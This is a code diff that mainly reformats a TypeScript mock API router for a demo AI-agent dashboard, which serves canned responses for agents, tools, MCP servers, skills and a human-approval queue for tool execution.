-    return { ...D.llmPool, chain: D.llmPool.chain.map((c) => ({ ...c, state: "ok", fails: 0, cooldown_secs: 0 })) };
-  if (seg[0] === "llm" && seg[1] === "profiles" && seg.length === 3 && m === "DELETE")
+    return {
+      ...D.llmPool,
+      chain: D.llmPool.chain.map((c) => ({
+        ...c,
+        state: "ok",
+        fails: 0,
+        cooldown_secs: 0,
+      })),
+    };
+  if (
+    seg[0] === "llm" &&
+    seg[1] === "profiles" &&
+    seg.length === 3 &&
+    m === "DELETE"
+  )
     return { deleted: Number(seg[2]) };
 
   // -- agents --
@@ -2232,42 +2895,67 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       builtin: false,
       enabled: true,
     };
-  if (seg[0] === "agents" && seg.length === 2 && m === "GET") return D.agentDetail(seg[1]);
-  if (seg[0] === "agents" && seg[2] === "triggers" && m === "GET") return { triggers: [] };
-  if (seg[0] === "agents" && seg[2] === "prompts") return { versions: D.agentDetail(seg[1]).versions };
-  if (seg[0] === "agents" && seg[2] === "variables") return { variables: D.agentDetail(seg[1]).variables };
+  if (seg[0] === "agents" && seg.length === 2 && m === "GET")
+    return D.agentDetail(seg[1]);
+  if (seg[0] === "agents" && seg[2] === "triggers" && m === "GET")
+    return { triggers: [] };
+  if (seg[0] === "agents" && seg[2] === "prompts")
+    return { versions: D.agentDetail(seg[1]).versions };
+  if (seg[0] === "agents" && seg[2] === "variables")
+    return { variables: D.agentDetail(seg[1]).variables };
   if (seg[0] === "agents" && seg[2] === "prompt" && seg[3] === "preview")
-    return { rendered: String(b.template ?? "").replace(/\{\{\.(\w+)\}\}/g, "«$1»") };
-  if (seg[0] === "agents" && seg[2] === "visibility" && m === "GET") return D.agentDetail(seg[1]).visibility;
+    return {
+      rendered: String(b.template ?? "").replace(/\{\{\.(\w+)\}\}/g, "<$1>"),
+    };
+  if (seg[0] === "agents" && seg[2] === "visibility" && m === "GET")
+    return D.agentDetail(seg[1]).visibility;
 
   // -- tools --
   if (path === "/tools" && m === "GET") return { tools: D.tools };
-  if (path === "/tools/custom" && m === "POST") return { key: String(b.key ?? "custom-tool") };
+  if (path === "/tools/custom" && m === "POST")
+    return { key: String(b.key ?? "custom-tool") };
   if (path === "/tools/custom/test")
-    return { output: "(demo) This is an example of tool execution output.", is_error: false };
+    return {
+      output: "(demo) This is an example of tool execution output.",
+      is_error: false,
+    };
 
   // -- mcp --
   if (path === "/mcp" && m === "GET") return { servers: D.mcpServers };
   if (path === "/mcp" && m === "POST") return { id: 3 };
-  if (seg[0] === "mcp" && seg[2] === "tools") return { tools: D.mcpToolsById[Number(seg[1])] ?? [] };
-  if (seg[0] === "mcp" && seg[2] === "refresh") return { tools: D.mcpToolsById[Number(seg[1])] ?? [] };
-  if (seg[0] === "mcp" && seg.length === 2 && m === "DELETE") return { deleted: Number(seg[1]) };
+  if (seg[0] === "mcp" && seg[2] === "tools")
+    return { tools: D.mcpToolsById[Number(seg[1])] ?? [] };
+  if (seg[0] === "mcp" && seg[2] === "refresh")
+    return { tools: D.mcpToolsById[Number(seg[1])] ?? [] };
+  if (seg[0] === "mcp" && seg.length === 2 && m === "DELETE")
+    return { deleted: Number(seg[1]) };
 
   // -- skills --
   if (path === "/skills" && m === "GET") return { skills: D.skills };
   if (path === "/skills/missing") return { missing: D.missingSkills };
   if (seg[0] === "skills" && seg[2] === "usage") return { calls: D.skillCalls };
-  if (path === "/skills" && m === "POST") return { name: String(b.name ?? "new-skill") };
-  if (seg[0] === "skills" && seg[2] === "files" && seg.length === 3) return { files: ["SKILL.md"] };
+  if (path === "/skills" && m === "POST")
+    return { name: String(b.name ?? "new-skill") };
+  if (seg[0] === "skills" && seg[2] === "files" && seg.length === 3)
+    return { files: ["SKILL.md"] };
   if (seg[0] === "skills" && seg[2] === "files" && seg.length >= 4)
     return {
-      content: "# SKILL.md\n\n(demo) This is an example description file for this skill.",
+      content:
+        "# SKILL.md\n\n(demo) This is an example description file for this skill.",
       file: seg.slice(3).join("/"),
     };
 
   // -- visibility --
-  if (seg[0] === "visibility" && seg[1] === "skill" && seg[2] && seg[2] !== "toggle" && m === "GET") {
-    return { agents: mockVisibility[`skill:${decodeURIComponent(seg[2])}`] ?? [] };
+  if (
+    seg[0] === "visibility" &&
+    seg[1] === "skill" &&
+    seg[2] &&
+    seg[2] !== "toggle" &&
+    m === "GET"
+  ) {
+    return {
+      agents: mockVisibility[`skill:${decodeURIComponent(seg[2])}`] ?? [],
+    };
   }
   if (seg[0] === "visibility" && seg[1] !== "skill" && seg[2] && m === "GET") {
     return { agents: mockVisibility[`${seg[1]}:${seg[2]}`] ?? [] };
@@ -2291,22 +2979,33 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
 
   // -- intercept --
   if (path === "/intercept/pending" && m === "GET")
-    return { pending: mockInterceptHistory.filter((r) => r.status === "pending") };
+    return {
+      pending: mockInterceptHistory.filter((r) => r.status === "pending"),
+    };
   if (seg[0] === "intercept" && seg[1] === "pending" && seg[3] === "decide") {
     const id = Number(seg[2]);
-    const row = mockInterceptHistory.find((r) => r.id === id) ?? mockInterceptPending.find((r) => r.id === id);
+    const row =
+      mockInterceptHistory.find((r) => r.id === id) ??
+      mockInterceptPending.find((r) => r.id === id);
     if (row?.status !== "pending")
-      throw new Error("This approval has already been processed or does not exist. Please refresh the records");
-    if (b.decision !== "allowed" && b.decision !== "denied") throw new Error("Invalid approval action");
+      throw new Error(
+        "This approval has already been processed or does not exist. Please refresh the records",
+      );
+    if (b.decision !== "allowed" && b.decision !== "denied")
+      throw new Error("Invalid approval action");
     row.status = b.decision;
     row.decided_at = new Date().toISOString();
     const detail = mockInterceptDetails[id];
     if (detail) {
       detail.effective_action = b.decision === "allowed" ? "allow" : "deny";
       detail.decision_reason =
-        b.decision === "allowed" ? "A human allowed the execution" : "A human denied the execution";
-      detail.execution_status = b.decision === "allowed" ? "unknown" : "not_executed";
-      detail.output = b.decision === "allowed" ? "Tools are not executed in demo mode." : "";
+        b.decision === "allowed"
+          ? "A human allowed the execution"
+          : "A human denied the execution";
+      detail.execution_status =
+        b.decision === "allowed" ? "unknown" : "not_executed";
+      detail.output =
+        b.decision === "allowed" ? "Tools are not executed in demo mode." : "";
     }
     return { ok: true };
   }
@@ -2315,20 +3014,35 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     if (!row) throw new Error("Approval record not found");
     return { ...row, audit: mockInterceptDetails[row.id] ?? null };
   }
-  if (seg[0] === "intercept" && seg[1] === "pending" && seg.length === 3 && m === "GET")
+  if (
+    seg[0] === "intercept" &&
+    seg[1] === "pending" &&
+    seg.length === 3 &&
+    m === "GET"
+  )
     return mockInterceptPending.find((p) => p.id === Number(seg[2])) ?? null;
-  if (path === "/intercept/history" || (seg[0] === "intercept" && seg[1] === "task")) {
+  if (
+    path === "/intercept/history" ||
+    (seg[0] === "intercept" && seg[1] === "task")
+  ) {
     const status = q.get("status") || "";
     const decisionSource = q.get("decision_source") || "";
     if (status && !["pending", "allowed", "denied", "timeout"].includes(status))
       throw new Error("Invalid approval status");
-    if (decisionSource && !["model", "rule", "unknown"].includes(decisionSource))
+    if (
+      decisionSource &&
+      !["model", "rule", "unknown"].includes(decisionSource)
+    )
       throw new Error("Invalid decision source");
     const filtered = mockInterceptHistory.filter((row) => {
       let source = row.decision_source;
       if (!source) {
         if (row.rule_id) source = "rule";
-        else if (row.reason?.startsWith("[模型]") || row.reason?.startsWith("[Model]")) source = "model";
+        else if (
+          row.reason?.startsWith("[\u6a21\u578b]") ||
+          row.reason?.startsWith("[Model]")
+        )
+          source = "model";
         else source = "unknown";
       }
       return (
@@ -2371,17 +3085,15 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
       daily: [],
     };
 
-  // -- 旁路提问(/btw):demo 无旁路会话 --
-  // 必须显式命中:路径以 s 结尾会被下面的读兜底判成集合返回 [],items 就成了 undefined.
   if (seg.at(-1) === "side-questions") {
-    if (m === "GET") return { items: [], current: null, next_cursor: 0, snapshot: null };
-    if (m === "POST") throw new Error("Follow-up questions are not supported in demo mode");
+    if (m === "GET")
+      return { items: [], current: null, next_cursor: 0, snapshot: null };
+    if (m === "POST")
+      throw new Error("Follow-up questions are not supported in demo mode");
   }
 
-  // -- 写操作兜底:成功但不落库 --
   if (["POST", "PUT", "PATCH", "DELETE"].includes(m)) return { ok: true };
 
-  // -- 读兜底:集合类给 [],其余 {} --
   return /(\/(tasks|profiles|conversations|rules|history|projects|tokens|agents|servers|skills|tools|findings|intents)s?$)|s$/.test(
     path,
   )
